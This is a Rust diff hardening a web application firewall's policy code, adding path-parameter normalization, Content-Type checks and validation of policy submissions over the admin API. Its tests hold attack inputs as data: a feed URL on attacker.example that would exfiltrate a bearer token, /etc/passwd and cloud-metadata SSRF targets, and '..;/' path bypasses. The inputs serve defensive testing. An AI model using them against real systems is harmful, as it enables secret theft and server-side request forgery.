@@ -7,7 +7,7 @@ use std::path::PathBuf;
 use std::sync::Arc;
 
 use anyhow::{Context, bail, ensure};
-use axum::http::{HeaderMap, HeaderName};
+use http::{HeaderMap, HeaderName};
 use regex::Regex;
 use serde::Deserialize;
 
@@ -398,14 +398,16 @@ pub struct Facts<'a> {
 impl Facts<'_> {
     pub fn user_agent(&self) -> Option<&str> {
         self.headers
-            .get(axum::http::header::USER_AGENT)
+            .get(http::header::USER_AGENT)
             .and_then(|v| v.to_str().ok())
     }
 }
 
-/// Percent-decode, use `/` for `\`, collapse repeated slashes and resolve
-/// `.`/`..` segments, so `/%61dmin`, `//admin` and `/x/../admin` all match
-/// a rule for `/admin`.
+/// Percent-decode, use `/` for `\`, drop path parameters (`;...` in a
+/// segment), collapse repeated slashes and resolve `.`/`..` segments, so
+/// `/%61dmin`, `//admin`, `/x/../admin`, `/admin;x` and `/x/..;/admin` all
+/// match a rule for `/admin`: Java servers (Tomcat, Jetty, Spring) route
+/// `/public/..;/admin` to `/admin`, and a rule must see what they see.
 pub fn normalize_path(raw: &str) -> String {
     let bytes = raw.as_bytes();
     let mut decoded = Vec::with_capacity(bytes.len());
@@ -426,6 +428,7 @@ pub fn normalize_path(raw: &str) -> String {
     let text = String::from_utf8_lossy(&decoded).replace('\\', "/");
     let mut segments: Vec<&str> = Vec::new();
     for segment in text.split('/') {
+        let segment = segment.split(';').next().unwrap_or_default();
         match segment {
             "" | "." => {}
             ".." => {
@@ -595,7 +598,7 @@ impl Matcher {
                 || self.method.iter().any(|m| m.eq_ignore_ascii_case(f.method)))
             && self.user_agent.as_ref().is_none_or(|r| {
                 f.headers
-                    .get(axum::http::header::USER_AGENT)
+                    .get(http::header::USER_AGENT)
                     .and_then(|v| v.to_str().ok())
                     .is_some_and(|ua| r.is_match(ua))
             })
@@ -704,7 +707,7 @@ pub struct SchemaCheck {
     prefix: bool,
     methods: Vec<String>,
     pub file: PathBuf,
-    pub validator: jsonschema::Validator,
+    pub validator: crate::json_schema::Validator,
 }
 
 pub struct SitePolicy {
@@ -743,16 +746,64 @@ impl SitePolicy {
 
     /// Whether responses of this content type are inspected.
     pub fn inspects(&self, content_type: Option<&str>) -> bool {
+        if !self.inspect_responses {
+            return false;
+        }
+        // RFC 9110 §5.3 allows proxies/HTTP2 to fold multiple `Content-Type`
+        // headers into one comma-separated value (e.g. `image/png, text/html`);
+        // treat any unquoted comma as an ambiguous multi-value Content-Type.
+        if content_type.is_some_and(has_unquoted_comma) {
+            return true;
+        }
         let media = content_type
             .and_then(|c| c.split(';').next())
             .map(|c| c.trim().to_ascii_lowercase())
             .unwrap_or_default();
-        self.inspect_responses
-            && self
-                .response_types
-                .iter()
-                .any(|t| t.eq_ignore_ascii_case(&media))
+        self.response_types
+            .iter()
+            .any(|t| t.eq_ignore_ascii_case(&media))
     }
+
+    /// Whether a response with `headers` should be inspected: checks every
+    /// `Content-Type` header value and treats duplicate, comma-folded, or
+    /// non-UTF-8 `Content-Type` headers as inspectable when response inspection
+    /// is on.
+    pub fn inspects_headers(&self, headers: &http::HeaderMap) -> bool {
+        if !self.inspect_responses {
+            return false;
+        }
+        let mut cts = headers.get_all(http::header::CONTENT_TYPE).iter();
+        let Some(first) = cts.next() else {
+            return self.inspects(None);
+        };
+        let mut matched = first.to_str().map_or(true, |s| self.inspects(Some(s)));
+        let mut duplicate = false;
+        for next in cts {
+            duplicate = true;
+            if next.to_str().map_or(true, |s| self.inspects(Some(s))) {
+                matched = true;
+            }
+        }
+        matched || duplicate
+    }
+}
+
+fn has_unquoted_comma(value: &str) -> bool {
+    let mut in_quotes = false;
+    let mut escaped = false;
+    for b in value.bytes() {
+        if escaped {
+            escaped = false;
+            continue;
+        }
+        match b {
+            b'\\' if in_quotes => escaped = true,
+            b'"' => in_quotes = !in_quotes,
+            b',' if !in_quotes => return true,
+            _ => {}
+        }
+    }
+    false
 }
 
 fn regex(field: &str, rule: &str, pattern: &str) -> anyhow::Result<Regex> {
@@ -760,6 +811,181 @@ fn regex(field: &str, rule: &str, pattern: &str) -> anyhow::Result<Regex> {
         .size_limit(1 << 20)
         .build()
         .with_context(|| format!("rule {rule}: invalid {field} regex"))
+}
+
+/// Host-trusted local filesystem paths (scoped strictly by role), secret-bearing
+/// feeds, and endpoints loaded from the local on-disk `policy_file`. Remote HTTP
+/// policy submissions (`POST /admin/v1/security/policy/validate` and
+/// `POST /admin/v1/security/policy`) may keep these unchanged in their original
+/// role, but cannot introduce new local filesystem paths, reuse a path across
+/// roles (e.g. `intel.export_token_file` as an `ip_sets.*.file`), redirect
+/// `bearer_token_file` to a different URL, mutate `antivirus.clamd`, or alter
+/// extension endpoints/credential files.
+#[derive(Clone, Debug, Default, PartialEq, serde::Serialize, serde::Deserialize)]
+pub struct TrustedPolicyRefs {
+    #[serde(default)]
+    pub ip_set_files: HashSet<PathBuf>,
+    #[serde(default)]
+    pub geo_country_db: Option<PathBuf>,
+    #[serde(default)]
+    pub geo_asn_db: Option<PathBuf>,
+    #[serde(default)]
+    pub schema_files: HashSet<PathBuf>,
+    #[serde(default)]
+    pub intel_export_token_file: Option<PathBuf>,
+    #[serde(default)]
+    pub bearer_token_feeds: HashSet<(String, PathBuf)>,
+    #[serde(default)]
+    pub feed_urls: HashSet<String>,
+    #[serde(default)]
+    pub antivirus_clamd: Option<String>,
+    #[serde(default)]
+    pub ext_sensitive: BTreeMap<String, toml::Value>,
+}
+
+fn collect_ext_sensitive(
+    prefix: &str,
+    value: &toml::Value,
+    out: &mut BTreeMap<String, toml::Value>,
+) {
+    match value {
+        toml::Value::Table(map) => {
+            for (k, v) in map {
+                let path = if prefix.is_empty() {
+                    k.clone()
+                } else {
+                    format!("{prefix}.{k}")
+                };
+                if matches!(
+                    k.as_str(),
+                    "endpoint" | "auth" | "model_dir" | "url" | "clamd"
+                ) || k.ends_with("_file")
+                    || k.ends_with("_dir")
+                    || k.ends_with("_path")
+                    || k.ends_with("_database")
+                {
+                    out.insert(path, v.clone());
+                } else {
+                    collect_ext_sensitive(&path, v, out);
+                }
+            }
+        }
+        toml::Value::Array(items) => {
+            for (idx, item) in items.iter().enumerate() {
+                collect_ext_sensitive(&format!("{prefix}[{idx}]"), item, out);
+            }
+        }
+        _ => {}
+    }
+}
+
+impl PolicyFile {
+    /// Extract the set of host-trusted local file references, secret-bearing
+    /// feeds, and sensitive endpoints from a policy loaded from local disk.
+    pub fn extract_trusted_refs(&self) -> TrustedPolicyRefs {
+        let mut refs = TrustedPolicyRefs::default();
+        for source in self.ip_sets.values() {
+            if let Some(p) = &source.file {
+                refs.ip_set_files.insert(p.clone());
+            }
+            if let Some(url) = &source.url {
+                refs.feed_urls.insert(url.clone());
+                if let Some(tok) = &source.bearer_token_file {
+                    refs.bearer_token_feeds.insert((url.clone(), tok.clone()));
+                }
+            }
+        }
+        refs.geo_country_db = self.geo.country_database.clone();
+        refs.geo_asn_db = self.geo.asn_database.clone();
+        for site in self.sites.values() {
+            for route in &site.schemas {
+                refs.schema_files.insert(route.schema_file.clone());
+            }
+        }
+        refs.intel_export_token_file = self.intel.as_ref().map(|i| i.export_token_file.clone());
+        if let Some(av) = &self.antivirus {
+            refs.antivirus_clamd = Some(av.clamd.clone());
+        }
+        for (section, value) in &self.ext {
+            collect_ext_sensitive(section, value, &mut refs.ext_sensitive);
+        }
+        refs
+    }
+
+    /// Verify that a policy submitted over the HTTP admin API does not
+    /// introduce arbitrary host filesystem paths, swap paths across roles,
+    /// redirect secret token files to new URLs, target private/internal SSRF
+    /// destinations, or alter host-only sockets/endpoints.
+    pub fn validate_remote_submission(&self, trusted: &TrustedPolicyRefs) -> anyhow::Result<()> {
+        for (name, source) in &self.ip_sets {
+            if let Some(path) = &source.file {
+                ensure!(
+                    trusted.ip_set_files.contains(path),
+                    "ip_sets.{name}.file cannot introduce or change local filesystem paths via HTTP policy API"
+                );
+            }
+            if let Some(tok) = &source.bearer_token_file {
+                let url = source.url.as_deref().ok_or_else(|| {
+                    anyhow::anyhow!("ip_sets.{name}.bearer_token_file requires a trusted url")
+                })?;
+                ensure!(
+                    trusted
+                        .bearer_token_feeds
+                        .contains(&(url.to_string(), tok.clone())),
+                    "ip_sets.{name}.bearer_token_file cannot reference a new file or redirect to a different url via HTTP policy API"
+                );
+            }
+            if let Some(url) = &source.url
+                && !trusted.feed_urls.contains(url)
+            {
+                super::feeds::validate_public_feed_url(url)
+                    .with_context(|| format!("ip_sets.{name}.url"))?;
+            }
+        }
+        if let Some(path) = &self.geo.country_database {
+            ensure!(
+                trusted.geo_country_db.as_ref() == Some(path),
+                "geo.country_database cannot introduce or change local filesystem paths via HTTP policy API"
+            );
+        }
+        if let Some(path) = &self.geo.asn_database {
+            ensure!(
+                trusted.geo_asn_db.as_ref() == Some(path),
+                "geo.asn_database cannot introduce or change local filesystem paths via HTTP policy API"
+            );
+        }
+        for (host, site) in &self.sites {
+            for route in &site.schemas {
+                ensure!(
+                    trusted.schema_files.contains(&route.schema_file),
+                    "sites.\"{host}\".schemas.schema_file cannot introduce or change local filesystem paths via HTTP policy API"
+                );
+            }
+        }
+        if let Some(intel) = &self.intel {
+            ensure!(
+                trusted.intel_export_token_file.as_ref() == Some(&intel.export_token_file),
+                "intel.export_token_file cannot introduce or change local filesystem paths via HTTP policy API"
+            );
+        }
+        if let Some(av) = &self.antivirus {
+            ensure!(
+                trusted.antivirus_clamd.as_deref() == Some(av.clamd.as_str()),
+                "antivirus.clamd cannot introduce or change local socket/TCP endpoints via HTTP policy API"
+            );
+        }
+        let mut incoming_ext = BTreeMap::new();
+        for (section, value) in &self.ext {
+            collect_ext_sensitive(section, value, &mut incoming_ext);
+        }
+        for (key, value) in &incoming_ext {
+            ensure!(
+                trusted.ext_sensitive.get(key) == Some(value),
+                "extension field `{key}` cannot introduce or change local files/endpoints via HTTP policy API"
+            );
+        }
+        Ok(())
+    }
 }
 
 impl Policy {
@@ -802,6 +1028,17 @@ impl Policy {
         feeds: &Feeds,
         config: &crate::config::Config,
     ) -> anyhow::Result<Self> {
+        Self::compile_with_trusted_feeds(file, feeds, config, None)
+    }
+
+    /// Compile a policy while enforcing SSRF-hardened `public_only` fetching on
+    /// any feed URL not listed in `trusted_feed_urls`.
+    pub fn compile_with_trusted_feeds(
+        file: PolicyFile,
+        feeds: &Feeds,
+        config: &crate::config::Config,
+        trusted_feed_urls: Option<&HashSet<String>>,
+    ) -> anyhow::Result<Self> {
         let mut watched = Vec::new();
         // The export token file is watched: a rotated token reloads.
         let file_intel_path = file.intel.as_ref().map(|i| i.export_token_file.clone());
@@ -839,7 +1076,13 @@ impl Policy {
                         .with_context(|| format!("ip_sets.{name}: bearer_token_file"))?;
                     headers.push(("authorization".into(), format!("Bearer {token}")));
                 }
-                set_feeds.push(feeds.register_with(url, source.refresh_secs, headers));
+                let public_only = trusted_feed_urls.is_some_and(|trusted| !trusted.contains(url));
+                set_feeds.push(feeds.register_with_policy(
+                    url,
+                    source.refresh_secs,
+                    headers,
+                    public_only,
+                ));
                 feed_urls.insert(url.clone());
             }
             ensure!(
@@ -1098,15 +1341,17 @@ impl Policy {
                 );
                 let text = std::fs::read_to_string(&route.schema_file)
                     .with_context(|| format!("reading {}", route.schema_file.display()))?;
-                let schema: serde_json::Value = serde_json::from_str(&text)
-                    .with_context(|| format!("{} is not JSON", route.schema_file.display()))?;
                 let base = std::fs::canonicalize(&route.schema_file)?;
-                let validator = jsonschema::options()
-                    .with_base_uri(format!("file://{}", base.display()))
-                    .build(&schema)
-                    .map_err(|e| {
-                        anyhow::anyhow!("{}: invalid schema: {e}", route.schema_file.display())
-                    })?;
+                // Relative references are files beside it; numbers are
+                // read exactly.
+                let validator = crate::json_schema::Validator::from_text(
+                    &text,
+                    &format!("file://{}", base.display()),
+                    &crate::json_schema::file_loader,
+                )
+                .map_err(|e| {
+                    anyhow::anyhow!("{}: invalid schema: {e:#}", route.schema_file.display())
+                })?;
                 watched.push(route.schema_file.clone());
                 let (path, prefix) = match route.path.strip_suffix('*') {
                     Some(p) => (p.to_string(), true),
@@ -1287,6 +1532,12 @@ mod tests {
         assert_eq!(normalize_path("/"), "/");
         assert_eq!(normalize_path(""), "/");
         assert_eq!(normalize_path("/a%2"), "/a%2");
+        // Path parameters, as Java servers read them.
+        assert_eq!(normalize_path("/admin;jsessionid=1"), "/admin");
+        assert_eq!(normalize_path("/admin;x/panel"), "/admin/panel");
+        assert_eq!(normalize_path("/public/..;/admin"), "/admin");
+        assert_eq!(normalize_path("/public/%2e%2e%3b/admin"), "/admin");
+        assert_eq!(normalize_path("/;x/admin"), "/admin");
     }
 
     #[tokio::test]
@@ -1362,7 +1613,7 @@ mod tests {
 
     #[tokio::test]
     async fn geo_conditions_and_rate_limit_keys() {
-        let dir = std::env::temp_dir().join(format!("wafi-policy-{}", fastrand::u64(..)));
+        let dir = std::env::temp_dir().join(format!("wafi-policy-{}", wafi_common::rand::u64(..)));
         std::fs::create_dir_all(&dir).unwrap();
         let db = dir.join("geo.mmdb");
         std::fs::write(
@@ -1447,6 +1698,127 @@ mod tests {
                     .unwrap_or_else(|| panic!("accepted: {text}"))
             );
             assert!(err.contains(needle), "{text}: {err}");
+        }
+    }
+
+    #[test]
+    fn pass5_alert4_remote_policy_blocks_arbitrary_files_secret_exfil_and_ssrf() {
+        // Baseline host-trusted policy loaded from local disk.
+        let trusted_file = Policy::parse(
+            r#"
+            [ip_sets.partner]
+            url = "https://partner.internal/.wafi/intel"
+            bearer_token_file = "/etc/wafi/partner.token"
+            [antivirus]
+            clamd = "unix:/run/clamav/clamd.ctl"
+            "#,
+        )
+        .unwrap();
+        let trusted = trusted_file.extract_trusted_refs();
+
+        // Keeping trusted references intact while editing rules succeeds.
+        let ok_remote = Policy::parse(
+            r#"
+            [ip_sets.partner]
+            url = "https://partner.internal/.wafi/intel"
+            bearer_token_file = "/etc/wafi/partner.token"
+            [antivirus]
+            clamd = "unix:/run/clamav/clamd.ctl"
+            [[rules]]
+            name = "new-rule"
+            action = "block"
+            when = { path = ["/evil"] }
+            "#,
+        )
+        .unwrap();
+        assert!(ok_remote.validate_remote_submission(&trusted).is_ok());
+
+        // Introducing arbitrary local file paths, redirecting bearer_token_file,
+        // targeting private/metadata URLs, or mutating antivirus.clamd fails.
+        for bad_toml in [
+            "[ip_sets.leak]\nfile = \"/var/lib/wafi/admin-session.key\"",
+            "[geo]\ncountry_database = \"/etc/passwd\"",
+            "[intel]\nexport_token_file = \"/etc/wafi/admin.token\"",
+            "[ip_sets.exfil]\nurl = \"https://attacker.example/steal\"\nbearer_token_file = \"/etc/wafi/partner.token\"",
+            "[ip_sets.ssrf]\nurl = \"http://169.254.169.254/latest/meta-data/\"",
+            "[ip_sets.ssrf2]\nurl = \"https://127.0.0.1/internal\"",
+            "[antivirus]\nclamd = \"tcp:127.0.0.1:6379\"",
+        ] {
+            let parsed = Policy::parse(bad_toml).unwrap();
+            assert!(
+                parsed.validate_remote_submission(&trusted).is_err(),
+                "remote policy must reject: {bad_toml}"
+            );
+        }
+
+        // IpSet::parse error must not echo raw file contents verbatim.
+        let secret = "super-secret-admin-session-key-deadbeef";
+        let err = format!("{:#}", IpSet::parse([secret]).unwrap_err());
+        assert!(
+            !err.contains(secret),
+            "IpSet::parse error leaked raw content: {err}"
+        );
+    }
+
+    #[test]
+    fn pass6_inspects_headers_checks_all_content_type_values() {
+        let insp = SitePolicy {
+            inspect_responses: true,
+            response_types: vec!["text/html".into(), "application/json".into()],
+            response_limit_bytes: 1024,
+            schemas: Vec::new(),
+            scan_uploads: false,
+            websocket: None,
+        };
+        let mut single_safe = http::HeaderMap::new();
+        single_safe.insert(
+            http::header::CONTENT_TYPE,
+            http::HeaderValue::from_static("image/png"),
+        );
+        assert!(!insp.inspects_headers(&single_safe));
+
+        let mut dup = http::HeaderMap::new();
+        dup.append(
+            http::header::CONTENT_TYPE,
+            http::HeaderValue::from_static("image/png"),
+        );
+        dup.append(
+            http::header::CONTENT_TYPE,
+            http::HeaderValue::from_static("text/html"),
+        );
+        assert!(insp.inspects_headers(&dup));
+    }
+
+    #[test]
+    fn pass6_alert15_trusted_refs_are_role_scoped() {
+        let trusted_file = Policy::parse(
+            r#"
+            [geo]
+            country_database = "/var/lib/wafi/geo.mmdb"
+            [intel]
+            export_token_file = "/etc/wafi/intel-export.token"
+            [[sites.api.schemas]]
+            path = "/v1"
+            schema_file = "/etc/wafi/api-schema.json"
+            "#,
+        )
+        .unwrap();
+        let trusted = trusted_file.extract_trusted_refs();
+
+        // Cross-role file reuse must fail: none of the non-ip_set files may be
+        // referenced as an `ip_sets.*.file` (nor may a schema be swapped into geo).
+        for bad_toml in [
+            "[ip_sets.leak1]\nfile = \"/etc/wafi/intel-export.token\"",
+            "[ip_sets.leak2]\nfile = \"/etc/wafi/api-schema.json\"",
+            "[ip_sets.leak3]\nfile = \"/var/lib/wafi/geo.mmdb\"",
+            "[geo]\nasn_database = \"/var/lib/wafi/geo.mmdb\"",
+            "[[sites.api.schemas]]\npath = \"/v1\"\nschema_file = \"/etc/wafi/intel-export.token\"",
+        ] {
+            let parsed = Policy::parse(bad_toml).unwrap();
+            assert!(
+                parsed.validate_remote_submission(&trusted).is_err(),
+                "cross-role file reuse must be rejected: {bad_toml}"
+            );
         }
     }
 }
